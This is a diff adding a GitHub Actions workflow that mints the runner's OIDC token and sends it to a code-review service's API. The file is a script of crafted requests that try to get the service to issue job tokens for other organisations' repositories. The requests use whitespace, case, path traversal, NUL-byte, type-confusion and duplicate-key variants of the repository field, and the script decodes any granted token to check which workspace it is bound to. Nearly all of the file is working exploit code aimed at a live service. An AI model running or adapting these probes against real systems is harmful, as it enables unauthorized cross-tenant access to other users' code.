@@ -1,0 +1,104 @@
+name: i5013 repo matrix
+on:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - name: probe
+        run: |
+          OIDC=$(curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=macroscope" | jq -r .value)
+          export OIDC
+          python3 - <<'PY'
+          import os, json, time, base64, uuid, http.client
+          OIDC=os.environ['OIDC']
+          HOST='actions.macroscope.com'; PATH='/api/v1/github-actions/agent-runs'
+          R='antonyoww/ritual-chain-workshop'
+          PR1_HEAD='6c2d08bdcce5c1071e58e3201ec4878f86412555'
+          PR1_BASE='f50e17834af6982522752225c732b485e96e97e8'
+          def req(tag, body, timeout=30):
+              data=json.dumps(body).encode(); xid='i5013b-%s-%s'%(tag,uuid.uuid4().hex[:10])
+              h=[('Authorization','Bearer '+OIDC),('Accept','application/json'),('User-Agent','i5013b'),('X-Request-Id',xid),('X-Macroscope-Action-Version','v1'),('Content-Type','application/json'),('Content-Length',str(len(data)))]
+              conn=None
+              try:
+                  conn=http.client.HTTPSConnection(HOST,timeout=timeout)
+                  conn.putrequest('POST',PATH,skip_host=True,skip_accept_encoding=True)
+                  conn.putheader('Host',HOST)
+                  for k,v in h: conn.putheader(k,v)
+                  conn.endheaders(data)
+                  r=conn.getresponse(); raw=r.read(); st=r.status
+              except Exception as e:
+                  print('ERR',tag,repr(e)); return None,b''
+              finally:
+                  if conn: conn.close()
+              print('RESP',tag,'CODE',st,'BODY',raw.decode('utf-8','replace')[:300].replace('\n',' '))
+              return st,raw
+          def claims(tok):
+              try:
+                  p=tok.split('.')[1]; p+='='*(-len(p)%4); return json.loads(base64.urlsafe_b64decode(p))
+              except Exception as e: return {}
+          def base(repo):
+              return {'repository':repo,'review':{'kind':'approvability'},'commit':PR1_HEAD,'base':PR1_BASE,'pullRequest':1}
+          variants=[
+            ('v01_foreign', 'pingdotgg/t3code'),
+            ('v02_trailsp', 'pingdotgg/t3code '),
+            ('v03_leadsp',  ' pingdotgg/t3code'),
+            ('v04_trailtab','pingdotgg/t3code\t'),
+            ('v05_upper',   'PINGDOTGG/T3CODE'),
+            ('v06_prefix',  R+'X'),
+            ('v07_suffix',  'X'+R),
+            ('v08_pathcat', R+'/pingdotgg/t3code'),
+            ('v09_pathpre', 'pingdotgg/t3code/'+R),
+            ('v10_nameonly','ritual-chain-workshop'),
+            ('v11_forename','pingdotgg/ritual-chain-workshop'),
+            ('v12_nul',     R+'\x00pingdotgg/t3code'),
+            ('v13_spcat',   R+' pingdotgg/t3code'),
+            ('v14_own2',    'antonyoww/nextjs-boilerplate'),
+            ('v15_ownorg',  'antonyoww-labs-17a1e7/private-canary-5402f6'),
+            ('v16_public',  'prassoai/macroscope-actions'),
+            ('v17_emptyrid', ''),
+            ('v18_dotdot',  R+'/../pingdotgg/t3code'),
+            ('v19_upperown',R.upper()),
+          ]
+          for tag,repo in variants:
+              b=base(repo)
+              if tag=='v17_emptyrid': b['repositoryId']=1380592180
+              st,raw=req(tag,b)
+              if st==202:
+                  try: j=json.loads(raw)
+                  except Exception: j={}
+                  c=claims(j.get('jobToken') or '')
+                  print('BIND',tag,'runId',j.get('runId'),'wsPk',json.dumps(c.get('workspacePk')),'wf',c.get('workflowId'))
+              time.sleep(0.3)
+          # type-confusion on repository field
+          for tag,val in [('t01_num',12345),('t02_null',None),('t03_bool',True),('t04_arr',[R,'pingdotgg/t3code']),('t05_obj',{'full_name':R})]:
+              b=base(R); b['repository']=val
+              st,raw=req(tag,b)
+              if st==202:
+                  try: j=json.loads(raw)
+                  except Exception: j={}
+                  c=claims(j.get('jobToken') or '')
+                  print('BIND',tag,'wsPk',json.dumps(c.get('workspacePk')),'wf',c.get('workflowId'))
+              time.sleep(0.3)
+          # duplicate repository keys raw
+          for tag,rawbody in [('d01_foreign_last','{"repository":"%s","repository":"pingdotgg/t3code","review":{"kind":"approvability"},"commit":"%s","base":"%s","pullRequest":1}'%(R,PR1_HEAD,PR1_BASE)),
+                              ('d02_foreign_first','{"repository":"pingdotgg/t3code","repository":"%s","review":{"kind":"approvability"},"commit":"%s","base":"%s","pullRequest":1}'%(R,PR1_HEAD,PR1_BASE))]:
+              data=rawbody.encode(); xid='i5013b-%s-%s'%(tag,uuid.uuid4().hex[:10])
+              conn=http.client.HTTPSConnection(HOST,timeout=30)
+              conn.putrequest('POST',PATH,skip_host=True,skip_accept_encoding=True)
+              conn.putheader('Host',HOST)
+              for k,v in [('Authorization','Bearer '+OIDC),('Content-Type','application/json'),('X-Request-Id',xid),('X-Macroscope-Action-Version','v1'),('Content-Length',str(len(data)))]: conn.putheader(k,v)
+              conn.endheaders(data); r=conn.getresponse(); raw=r.read(); st=r.status; conn.close()
+              print('RESP',tag,'CODE',st,'BODY',raw.decode('utf-8','replace')[:300].replace('\n',' '))
+              if st==202:
+                  try: j=json.loads(raw)
+                  except Exception: j={}
+                  c=claims(j.get('jobToken') or '')
+                  print('BIND',tag,'wsPk',json.dumps(c.get('workspacePk')),'wf',c.get('workflowId'))
+              time.sleep(0.3)
+          print('DONE')
+          PY
